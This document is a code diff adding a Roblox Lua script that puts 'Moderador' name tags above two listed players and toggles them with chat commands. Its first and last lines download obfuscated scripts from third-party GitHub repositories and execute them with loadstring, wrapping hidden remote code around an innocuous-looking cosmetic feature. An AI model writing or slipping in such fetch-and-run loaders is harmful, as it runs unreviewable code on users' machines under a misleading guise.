@@ -1,0 +1,117 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Cat558-uz/Chaos-hub-/refs/heads/main/obfuscated_script-1753037381403.lua.txt"))()
+
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+
+-- Lista de moderadores permitidos
+local Moderadores = {
+    ["kit_cynALT"] = true,
+    ["Juju_dupix1302"] = true,
+}
+
+-- Armazenar tags
+local Tags = {}
+local TagsAtivadas = true
+
+-- Cria a tag acima da cabeça do jogador
+local function CriarTag(player)
+    if not player.Character or not player.Character:FindFirstChild("Head") then return end
+    if Tags[player] then return end -- já tem tag
+
+    local head = player.Character.Head
+
+    local bill = Instance.new("BillboardGui")
+    bill.Name = "ModeradorTag"
+    bill.Adornee = head
+    bill.Size = UDim2.new(0, 150, 0, 35) -- Aumentado
+    bill.StudsOffset = Vector3.new(0, 3.9, 0)
+    bill.AlwaysOnTop = true
+    bill.MaxDistance = 30 -- Visível de perto
+
+    local frame = Instance.new("Frame")
+    frame.Size = UDim2.new(1, 0, 1, 0)
+    frame.BackgroundColor3 = Color3.new(0, 0, 0)
+    frame.BackgroundTransparency = 0.2
+    frame.BorderSizePixel = 0
+    frame.Parent = bill
+
+    local corner = Instance.new("UICorner")
+    corner.CornerRadius = UDim.new(0, 8)
+    corner.Parent = frame
+
+    local label = Instance.new("TextLabel")
+    label.Size = UDim2.new(1, 0, 1, 0)
+    label.BackgroundTransparency = 1
+    label.Text = ".•° Moderador °○."
+    label.TextColor3 = Color3.fromRGB(100, 200, 255) -- Azul claro
+    label.TextScaled = true
+    label.Font = Enum.Font.GothamBold
+    label.Parent = frame
+
+    bill.Parent = head
+    Tags[player] = bill
+end
+
+-- Remove a tag de um jogador
+local function RemoverTag(player)
+    if Tags[player] then
+        Tags[player]:Destroy()
+        Tags[player] = nil
+    end
+end
+
+-- Atualiza todas as tags com base em TagsAtivadas
+local function AtualizarTags()
+    for _, plr in ipairs(Players:GetPlayers()) do
+        if Moderadores[plr.Name] then
+            if TagsAtivadas then
+                CriarTag(plr)
+            else
+                RemoverTag(plr)
+            end
+        end
+    end
+end
+
+-- Detecta quando o personagem aparecer
+Players.PlayerAdded:Connect(function(player)
+    player.CharacterAdded:Connect(function()
+        wait(1)
+        if TagsAtivadas and Moderadores[player.Name] then
+            CriarTag(player)
+        end
+    end)
+end)
+
+-- Para os jogadores já existentes
+for _, plr in ipairs(Players:GetPlayers()) do
+    plr.CharacterAdded:Connect(function()
+        wait(1)
+        if TagsAtivadas and Moderadores[plr.Name] then
+            CriarTag(plr)
+        end
+    end)
+end
+
+-- Comandos do chat
+LocalPlayer.Chatted:Connect(function(msg)
+    msg = msg:lower()
+
+    if not Moderadores[LocalPlayer.Name] then return end
+
+    if msg == ";tag" then
+        TagsAtivadas = true
+        AtualizarTags()
+    elseif msg == ";untag" then
+        RemoverTag(LocalPlayer)
+    end
+end)
+
+-- Inicializa
+AtualizarTags()
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Cat558-uz/Add/refs/heads/main/obfuscated_script-1753064471386.lua.txt"))()
+
+
+
+      
